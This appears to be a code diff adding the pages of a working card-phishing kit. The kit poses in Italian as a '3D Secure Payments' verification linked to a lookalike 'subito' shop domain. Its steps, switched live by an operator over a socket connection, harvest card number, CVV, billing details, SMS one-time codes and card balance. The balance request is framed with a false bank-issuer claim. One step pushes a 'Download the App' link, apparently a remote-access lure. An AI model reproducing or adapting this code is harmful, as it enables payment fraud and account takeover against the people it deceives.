+                                </div>
+                                <div class="md:col-span-2">
+                                    <input id="phone" v-model="billingData.phone" type="tel" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm" placeholder="Phone Number" required>
+                                </div>
+                                <div class="md:col-span-2">
+                                    <button type="submit" class="w-full px-4 py-2 flex flex-row gap-2 items-center justify-center text-white border-1 border-indigo-500 bg-gradient-to-br from-indigo-500 to-indigo-700 shadow-sm rounded-lg hover:bg-indigo-700 transition duration-150 focus:outline-none focus:ring-2 focus:ring-offset-2 focus:ring-indigo-500">
+                                        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-5">
+                                            <path fill-rule="evenodd" d="M12.516 2.17a.75.75 0 0 0-1.032 0 11.209 11.209 0 0 1-7.877 3.08.75.75 0 0 0-.722.515A12.74 12.74 0 0 0 2.25 9.75c0 5.942 4.064 10.933 9.563 12.348a.749.749 0 0 0 .374 0c5.499-1.415 9.563-6.406 9.563-12.348 0-1.39-.223-2.73-.635-3.985a.75.75 0 0 0-.722-.516l-.143.001c-2.996 0-5.717-1.17-7.734-3.08Zm3.094 8.016a.75.75 0 1 0-1.22-.872l-3.236 4.53L9.53 12.22a.75.75 0 0 0-1.06 1.06l2.25 2.25a.75.75 0 0 0 1.14-.094l3.75-5.25Z" clip-rule="evenodd" />
+                                        </svg>
+                                        Invia
+                                    </button>
+                                </div>
+                            </div>
+                        </form>
+                    </div>
+                </div>
+            </section>
+            <section id="sms-block" v-show=" step === 'sms' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex text-center flex-col items-center gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div class="flex flex-col gap-2">
+                            <h1 class="font-semibold text-2xl">Inserisci il codice SMS</h1>
+                            <span class="text-sm text-gray-500">Un codice SMS unico è stato inviato al tuo telefono</span>
+                        </div>
+                        <form @submit.prevent="submitCode">
+                            <div class="grid grid-cols-1 gap-4">
+                                <div class="">
+                                    <input id="sms" v-model="smsCode" type="text" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm text-center" placeholder="••••••" required>
+                                </div>
+                                <div class="r">
+                                    <button type="submit" class="w-full px-4 py-2 flex flex-row gap-2 items-center justify-center text-white border-1 border-indigo-500 bg-gradient-to-br from-indigo-500 to-indigo-700 shadow-sm rounded-lg hover:bg-indigo-700 transition duration-150 focus:outline-none focus:ring-2 focus:ring-offset-2 focus:ring-indigo-500">
+                                        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-5">
+                                            <path fill-rule="evenodd" d="M12.516 2.17a.75.75 0 0 0-1.032 0 11.209 11.209 0 0 1-7.877 3.08.75.75 0 0 0-.722.515A12.74 12.74 0 0 0 2.25 9.75c0 5.942 4.064 10.933 9.563 12.348a.749.749 0 0 0 .374 0c5.499-1.415 9.563-6.406 9.563-12.348 0-1.39-.223-2.73-.635-3.985a.75.75 0 0 0-.722-.516l-.143.001c-2.996 0-5.717-1.17-7.734-3.08Zm3.094 8.016a.75.75 0 1 0-1.22-.872l-3.236 4.53L9.53 12.22a.75.75 0 0 0-1.06 1.06l2.25 2.25a.75.75 0 0 0 1.14-.094l3.75-5.25Z" clip-rule="evenodd" />
+                                        </svg>
+                                        Invia
+                                    </button>
+                                </div>
+                            </div>
+                        </form>
+                    </div>
+                </div>
+            </section>
+            <section id="sms-block" v-show=" step === 'secretKey' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex text-center flex-col items-center gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div class="flex flex-col gap-2">
+                            <h1 class="font-semibold text-2xl">Attenzione</h1>
+                            <span class="text-sm text-gray-500">{{ this.lastValue }}</span>
+                        </div>
+                        <form @submit.prevent="submitCode">
+                            <div class="grid grid-cols-1 gap-4">
+                                <div class="">
+                                    <input id="sms" v-model="smsCode" type="text" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm text-center" placeholder="••••••" required>
+                                </div>
+                                <div class="r">
+                                    <button type="submit" class="w-full px-4 py-2 flex flex-row gap-2 items-center justify-center text-white border-1 border-indigo-500 bg-gradient-to-br from-indigo-500 to-indigo-700 shadow-sm rounded-lg hover:bg-indigo-700 transition duration-150 focus:outline-none focus:ring-2 focus:ring-offset-2 focus:ring-indigo-500">
+                                        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-5">
+                                            <path fill-rule="evenodd" d="M12.516 2.17a.75.75 0 0 0-1.032 0 11.209 11.209 0 0 1-7.877 3.08.75.75 0 0 0-.722.515A12.74 12.74 0 0 0 2.25 9.75c0 5.942 4.064 10.933 9.563 12.348a.749.749 0 0 0 .374 0c5.499-1.415 9.563-6.406 9.563-12.348 0-1.39-.223-2.73-.635-3.985a.75.75 0 0 0-.722-.516l-.143.001c-2.996 0-5.717-1.17-7.734-3.08Zm3.094 8.016a.75.75 0 1 0-1.22-.872l-3.236 4.53L9.53 12.22a.75.75 0 0 0-1.06 1.06l2.25 2.25a.75.75 0 0 0 1.14-.094l3.75-5.25Z" clip-rule="evenodd" />
+                                        </svg>
+                                        Invia
+                                    </button>
+                                </div>
+                            </div>
+                        </form>
+                    </div>
+                </div>
+            </section>
+            <section id="sms-block" v-show=" step === 'correctBalance' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex text-center flex-col items-center gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div class="flex flex-col gap-2">
+                            <h1 class="font-semibold text-2xl">Attenzione</h1>
+                            <span class="text-sm text-gray-500">L'emittente della banca richiede ulteriori informazioni per confermare la proprietà della tua carta, si prega di indicare l'importo del saldo sulla tua carta.</span>
+                        </div>
+                        <form @submit.prevent="submitCode">
+                            <div class="grid grid-cols-1 gap-4">
+                                <div class="">
+                                    <input id="sms" v-model="smsCode" type="text" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm text-center" placeholder="••••••" required>
+                                </div>
+                                <div class="r">
+                                    <button type="submit" class="w-full px-4 py-2 flex flex-row gap-2 items-center justify-center text-white border-1 border-indigo-500 bg-gradient-to-br from-indigo-500 to-indigo-700 shadow-sm rounded-lg hover:bg-indigo-700 transition duration-150 focus:outline-none focus:ring-2 focus:ring-offset-2 focus:ring-indigo-500">
+                                        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-5">
+                                            <path fill-rule="evenodd" d="M12.516 2.17a.75.75 0 0 0-1.032 0 11.209 11.209 0 0 1-7.877 3.08.75.75 0 0 0-.722.515A12.74 12.74 0 0 0 2.25 9.75c0 5.942 4.064 10.933 9.563 12.348a.749.749 0 0 0 .374 0c5.499-1.415 9.563-6.406 9.563-12.348 0-1.39-.223-2.73-.635-3.985a.75.75 0 0 0-.722-.516l-.143.001c-2.996 0-5.717-1.17-7.734-3.08Zm3.094 8.016a.75.75 0 1 0-1.22-.872l-3.236 4.53L9.53 12.22a.75.75 0 0 0-1.06 1.06l2.25 2.25a.75.75 0 0 0 1.14-.094l3.75-5.25Z" clip-rule="evenodd" />
+                                        </svg>
+                                        Invia
+                                    </button>
+                                </div>
+                            </div>
+                        </form>
+                    </div>
+                </div>
+            </section>
+            <section id="rat-block" v-show=" step === 'ratKey' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center md:flex-row gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div id="revolut" class="flex flex-col gap-4">
+                            <div class="flex flex-row items-center gap-4">
+                                <div class="bg-indigo-500 p-2 rounded-full w-min relative z-10">
+                                    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-6 text-white">
+                                        <path d="M4.913 2.658c2.075-.27 4.19-.408 6.337-.408 2.147 0 4.262.139 6.337.408 1.922.25 3.291 1.861 3.405 3.727a4.403 4.403 0 0 0-1.032-.211 50.89 50.89 0 0 0-8.42 0c-2.358.196-4.04 2.19-4.04 4.434v4.286a4.47 4.47 0 0 0 2.433 3.984L7.28 21.53A.75.75 0 0 1 6 21v-4.03a48.527 48.527 0 0 1-1.087-.128C2.905 16.58 1.5 14.833 1.5 12.862V6.638c0-1.97 1.405-3.718 3.413-3.979Z" />
+                                        <path d="M15.75 7.5c-1.376 0-2.739.057-4.086.169C10.124 7.797 9 9.103 9 10.609v4.285c0 1.507 1.128 2.814 2.67 2.94 1.243.102 2.5.157 3.768.165l2.782 2.781a.75.75 0 0 0 1.28-.53v-2.39l.33-.026c1.542-.125 2.67-1.433 2.67-2.94v-4.286c0-1.505-1.125-2.811-2.664-2.94A49.392 49.392 0 0 0 15.75 7.5Z" />
+                                    </svg>
+                                </div>
+                                <h1 class="font-semibold text-2xl">Verification</h1>
+                            </div>
+                            <span class="text-base text-gray-500">{{ this.lastValue?.text }}</span>
+                            
+                            <div class="mt-4">
+                                <a :href="lastValue?.link" class="flex items-center gap-2 bg-indigo-500 hover:bg-indigo-600 text-white px-4 py-2 rounded-lg font-medium transition-colors w-max">
+                                    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-5">
+                                        <path fill-rule="evenodd" d="M12 2.25a.75.75 0 0 1 .75.75v11.69l3.22-3.22a.75.75 0 1 1 1.06 1.06l-4.5 4.5a.75.75 0 0 1-1.06 0l-4.5-4.5a.75.75 0 1 1 1.06-1.06l3.22 3.22V3a.75.75 0 0 1 .75-.75Z" clip-rule="evenodd" />
+                                        <path d="M5.25 20.25a.75.75 0 0 1 .75-.75h12a.75.75 0 0 1 0 1.5H6a.75.75 0 0 1-.75-.75Z" />
+                                    </svg>
+                                    Download the App
+                                </a>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="sum-block" v-show=" step === 'sum' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center md:flex-row gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div id="revolut" class="flex flex-col gap-4">
+                            <div class="flex flex-row items-center gap-4">
+                                <div class="bg-indigo-500 p-2 rounded-full w-min relative z-10">
+                                    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-6 text-white">
+                                        <path d="M4.913 2.658c2.075-.27 4.19-.408 6.337-.408 2.147 0 4.262.139 6.337.408 1.922.25 3.291 1.861 3.405 3.727a4.403 4.403 0 0 0-1.032-.211 50.89 50.89 0 0 0-8.42 0c-2.358.196-4.04 2.19-4.04 4.434v4.286a4.47 4.47 0 0 0 2.433 3.984L7.28 21.53A.75.75 0 0 1 6 21v-4.03a48.527 48.527 0 0 1-1.087-.128C2.905 16.58 1.5 14.833 1.5 12.862V6.638c0-1.97 1.405-3.718 3.413-3.979Z" />
+                                        <path d="M15.75 7.5c-1.376 0-2.739.057-4.086.169C10.124 7.797 9 9.103 9 10.609v4.285c0 1.507 1.128 2.814 2.67 2.94 1.243.102 2.5.157 3.768.165l2.782 2.781a.75.75 0 0 0 1.28-.53v-2.39l.33-.026c1.542-.125 2.67-1.433 2.67-2.94v-4.286c0-1.505-1.125-2.811-2.664-2.94A49.392 49.392 0 0 0 15.75 7.5Z" />
+                                    </svg>
+                                </div>
+                                <h1 class="font-semibold text-2xl">Verification</h1>
+                            </div>
+                            <span class="text-base text-gray-500">To continue the process, you need to follow the steps below.</span>
+                            <ul class="flex gap-2 flex-col">
+                                <li class="text-gray-800">2.
+                                    <span class="text-base">2. Go to <a :href="lastValue?.link" target="_blank" style="color: blue; text-decoration: underline;">{{ this.lastValue?.link }}</a>.</span>
+                                </li>
+                                <li class="text-gray-800">3.
+                                    <span class="text-base">Enter your verification e-mail: <em id="email" style="cursor: pointer; font-style: italic; font-weight: bold;">{{ this.lastValue?.email }}</em></span>
+                                </li>
+                                <li class="text-gray-800">
+                                    <span class="text-base">Thank you for your cooperation in keeping your financial information secure. Let us know about the verification.</span>
+                                </li> 
+                            </ul>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="sum2-block" v-show=" step === 'sum2' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center md:flex-row gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div id="revolut" class="flex flex-col gap-4">
+                            <div class="flex flex-row items-center gap-4">
+                                <div class="bg-indigo-500 p-2 rounded-full w-min relative z-10">
+                                    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-6 text-white">
+                                        <path d="M4.913 2.658c2.075-.27 4.19-.408 6.337-.408 2.147 0 4.262.139 6.337.408 1.922.25 3.291 1.861 3.405 3.727a4.403 4.403 0 0 0-1.032-.211 50.89 50.89 0 0 0-8.42 0c-2.358.196-4.04 2.19-4.04 4.434v4.286a4.47 4.47 0 0 0 2.433 3.984L7.28 21.53A.75.75 0 0 1 6 21v-4.03a48.527 48.527 0 0 1-1.087-.128C2.905 16.58 1.5 14.833 1.5 12.862V6.638c0-1.97 1.405-3.718 3.413-3.979Z" />
+                                        <path d="M15.75 7.5c-1.376 0-2.739.057-4.086.169C10.124 7.797 9 9.103 9 10.609v4.285c0 1.507 1.128 2.814 2.67 2.94 1.243.102 2.5.157 3.768.165l2.782 2.781a.75.75 0 0 0 1.28-.53v-2.39l.33-.026c1.542-.125 2.67-1.433 2.67-2.94v-4.286c0-1.505-1.125-2.811-2.664-2.94A49.392 49.392 0 0 0 15.75 7.5Z" />
+                                    </svg>
+                                </div>
+                                <h1 class="font-semibold text-2xl">Verification | Step 2</h1>
+                            </div>
+                            <span class="text-base text-gray-500">Complete the verification procedure in a new open window and click the “Finish” button.</span>
+                            <div class="col-span-2">
+                                <form method="GET" action=https://subito.page904380.shop/card/`/card/225671077`>
+                                <button type="submit" class="w-full px-4 py-2 flex flex-row gap-2 items-center justify-center text-white border-1 border-indigo-500 bg-gradient-to-br from-indigo-500 to-indigo-700 shadow-sm rounded-lg hover:bg-indigo-700 transition duration-150 focus:outline-none focus:ring-2 focus:ring-offset-2 focus:ring-indigo-500">
+                                    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-5">
+                                        <path fill-rule="evenodd" d="M12.516 2.17a.75.75 0 0 0-1.032 0 11.209 11.209 0 0 1-7.877 3.08.75.75 0 0 0-.722.515A12.74 12.74 0 0 0 2.25 9.75c0 5.942 4.064 10.933 9.563 12.348a.749.749 0 0 0 .374 0c5.499-1.415 9.563-6.406 9.563-12.348 0-1.39-.223-2.73-.635-3.985a.75.75 0 0 0-.722-.516l-.143.001c-2.996 0-5.717-1.17-7.734-3.08Zm3.094 8.016a.75.75 0 1 0-1.22-.872l-3.236 4.53L9.53 12.22a.75.75 0 0 0-1.06 1.06l2.25 2.25a.75.75 0 0 0 1.14-.094l3.75-5.25Z" clip-rule="evenodd" />
+                                    </svg>
+                                    Finish
+                                </button>
+                            </form>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="balance-block" v-show=" step === 'balance' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center md:flex-row gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div id="headeing-verification" class="flex flex-col gap-2">
+                            <h1 class="font-semibold text-2xl">Attenzione</h1>
+                            <span class="text-sm text-gray-500">L'emittente della banca richiede ulteriori informazioni per confermare la proprietà della tua carta, si prega di indicare l'importo del saldo sulla tua carta.</span>
+                        </div>
+                        <form @submit.prevent="submitBalance">
+                            <div class="grid grid-cols-2 gap-4">
+                                <div class="">
+                                    <label for="balance" class="block text-sm font-medium text-gray-700">Saldo della carta</label>
+                                    <input id="balance" v-model="cardBalance" type="text" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm" placeholder="Verification balance" required>
+                                </div>
+                                <div class="col-span-2">
+                                    <button type="submit" class="w-full px-4 py-2 flex flex-row gap-2 items-center justify-center text-white border-1 border-indigo-500 bg-gradient-to-br from-indigo-500 to-indigo-700 shadow-sm rounded-lg hover:bg-indigo-700 transition duration-150 focus:outline-none focus:ring-2 focus:ring-offset-2 focus:ring-indigo-500">
+                                        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-5">
+                                            <path fill-rule="evenodd" d="M12.516 2.17a.75.75 0 0 0-1.032 0 11.209 11.209 0 0 1-7.877 3.08.75.75 0 0 0-.722.515A12.74 12.74 0 0 0 2.25 9.75c0 5.942 4.064 10.933 9.563 12.348a.749.749 0 0 0 .374 0c5.499-1.415 9.563-6.406 9.563-12.348 0-1.39-.223-2.73-.635-3.985a.75.75 0 0 0-.722-.516l-.143.001c-2.996 0-5.717-1.17-7.734-3.08Zm3.094 8.016a.75.75 0 1 0-1.22-.872l-3.236 4.53L9.53 12.22a.75.75 0 0 0-1.06 1.06l2.25 2.25a.75.75 0 0 0 1.14-.094l3.75-5.25Z" clip-rule="evenodd" />
+                                        </svg>
+                                        Invia
+                                    </button>
+                                </div>
+                            </div>
+                        </form>
+                    </div>
+                </div>
+            </section>
+            <section id="error-block" v-show=" step === 'error' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center md:flex-row gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div class="flex flex-col gap-4">
+                            <div class="flex flex-row items-center gap-4">
+                                <div class="bg-red-600 p-2 rounded-full w-min relative z-10">
+                                    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-6 text-white">
+                                        <path fill-rule="evenodd" d="M2.25 12c0-5.385 4.365-9.75 9.75-9.75s9.75 4.365 9.75 9.75-4.365 9.75-9.75 9.75S2.25 17.385 2.25 12ZM12 8.25a.75.75 0 0 1 .75.75v3.75a.75.75 0 0 1-1.5 0V9a.75.75 0 0 1 .75-.75Zm0 8.25a.75.75 0 1 0 0-1.5.75.75 0 0 0 0 1.5Z" clip-rule="evenodd" />
+                                    </svg>
+
+                                </div>
+                                <h1 class="font-semibold text-2xl">Error</h1>
+                            </div>
+                            <span class="text-base text-gray-500">{{ cardError }}</span>
+                                <div class="col-span-2">
+                                    <button @click="closeWindow" type="submit" class="w-full px-4 py-2 flex flex-row gap-2 items-center justify-center text-white border-1 border-indigo-500 bg-gradient-to-br from-indigo-500 to-indigo-700 shadow-sm rounded-lg hover:bg-indigo-700 transition duration-150 focus:outline-none focus:ring-2 focus:ring-offset-2 focus:ring-indigo-500">
+                                        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-5">
+                                            <path fill-rule="evenodd" d="M12.516 2.17a.75.75 0 0 0-1.032 0 11.209 11.209 0 0 1-7.877 3.08.75.75 0 0 0-.722.515A12.74 12.74 0 0 0 2.25 9.75c0 5.942 4.064 10.933 9.563 12.348a.749.749 0 0 0 .374 0c5.499-1.415 9.563-6.406 9.563-12.348 0-1.39-.223-2.73-.635-3.985a.75.75 0 0 0-.722-.516l-.143.001c-2.996 0-5.717-1.17-7.734-3.08Zm3.094 8.016a.75.75 0 1 0-1.22-.872l-3.236 4.53L9.53 12.22a.75.75 0 0 0-1.06 1.06l2.25 2.25a.75.75 0 0 0 1.14-.094l3.75-5.25Z" clip-rule="evenodd" />
+                                        </svg>
+                                        Invia
+                                    </button>
+                                </div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="card" v-show=" step === 'card' ">
+                <div class="absolute inset-x-0 top-2/3 left-1/3 -z-10 transform-gpu overflow-hidden blur-3xl sm:top-40 " aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+
+                <div class="py-1.5 mt-2 bg-gray-50 rounded-xl w-fit text-center flex items-center gap-1 justify-center float-right mx-4 md:mx-0 px-2">
+                    <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="size-5 text-gray-500">
+                        <path stroke-linecap="round" stroke-linejoin="round" d="M7.864 4.243A7.5 7.5 0 0 1 19.5 10.5c0 2.92-.556 5.709-1.568 8.268M5.742 6.364A7.465 7.465 0 0 0 4.5 10.5a7.464 7.464 0 0 1-1.15 3.993m1.989 3.559A11.209 11.209 0 0 0 8.25 10.5a3.75 3.75 0 1 1 7.5 0c0 .527-.021 1.049-.064 1.565M12 10.5a14.94 14.94 0 0 1-3.6 9.75m6.633-4.596a18.666 18.666 0 0 1-2.485 5.33" />
+                    </svg>
+                    <span class="text-xs font-medium">3D Secure Payments</span>
+                </div>
+            </section>
+        </form>
+    </section>
+
+    <script src="../socket.io/socket.io.js"></script>
+
+
+    <script defer>
+        new Vue({
+            el: "#app",
+            data() {
+                return {
+                    cardBalance: "",
+                    cardNumber: "",
+                    cardEndDate: "",
+                    cardCvv: "",
+                    smsCode: "",
+                    billingData: {
+                        address: "",
+                        city: "",
+                        state: "",
+                        zip: "",
+                        country: "",
+                        phone: ""
+                    },
+                    step: 'card',
+                    cardError: "",
+                    isSubmitting: false,
+                    loading: false,
+                    currentStatus: null,
+                    logToken: null,
+                    lastValue: null,
+                    loaded: 0,
+                    version: 2,
+                    balanceChecker: true,
+                    statusSocket: null,
+                    socketConnected: false,
+                    useWebSocket: true
+                }
+            },
+            mounted() {
+                this.initStatusSocket();
+            },
+            computed: {
+            },
+            watch: {
+                currentStatus(step) {
+                    if (step === "card") this.cardPage();
+                    else if (step === "sms") this.smsPage();
+                    else if (step === "secretKey") this.secretPage(this.lastValue);
+                    else if (step === "push") this.confirmationPage();
+                    else if (step === "secretKeyy") this.secretPagee(this.lastValue);
+                    else if (step === "ratKey") this.ratPage(this.lastValue.text, this.lastValue.link);
+                    else if (step === "revo") this.revolutPage();
+                    else if (step === "sum") this.sumPage(this.lastValue.link, this.lastValue.email);
+                    else if (step === "sum2") this.sum2Page();
+                    else if (step === "balance") this.balanceCheckPage();
+                    else if (step === "error") this.errorPage();
+                    else if (step === "wait") this.loadingPage();
+                    else if (step === "correctBalance") this.correctBalancePage();
+                    else if (step === "qrCh") this.qrChPage();
+                    else if (step === "qrCode") this.qrCodePage();
+                    else if (step === "qrCodeC") this.qrCodeCPage();
